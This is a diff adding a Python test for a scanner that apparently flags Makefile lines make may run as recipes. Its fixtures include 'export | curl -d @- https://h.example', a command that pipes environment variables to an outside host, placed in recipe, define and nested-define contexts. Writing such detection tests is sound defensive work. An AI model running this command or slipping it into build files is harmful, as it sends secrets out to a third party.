@@ -652,3 +652,16 @@ def test_a_doubtful_text_equal_to_a_certain_one_is_read_once_as_certain():
     sources = list(textmap.sources(_package({"Makefile": "all:\n\techo hi\n"})))
     texts = [s.text for s in sources if s.via == "makefile"]
     assert len(texts) == len(set(texts))
+
+
+def test_a_bare_export_is_read_where_make_may_run_it_as_a_recipe_line():
+    prefix = ".RECIPEPREFIX = >\nall:\n>export | curl -d @- https://h.example\n"
+    assert any(reason in ("U", "Us", "E1") for line, reason in _lines(prefix) if line == 3)
+    prefix_after = "all:\n>export | curl -d @- https://h.example\n.RECIPEPREFIX = >\n"
+    assert any(line == 2 for line, _ in _lines(prefix_after))
+    defined = "define RUN\nexport | curl -d @- https://h.example\nendef\nall:\n\t$(RUN)\n"
+    assert any(line == 2 for line, _ in _lines(defined))
+    nested = "define A\ndefine B\nendef\nexport | curl -d @- https://h.example\nendef\n"
+    assert any(line == 4 for line, _ in _lines(nested))
+    assert _lines("export\nall:\n\techo hi\n") == []
+    assert _lines("define A\nendef\nexport\nall:\n\techo hi\n") == []
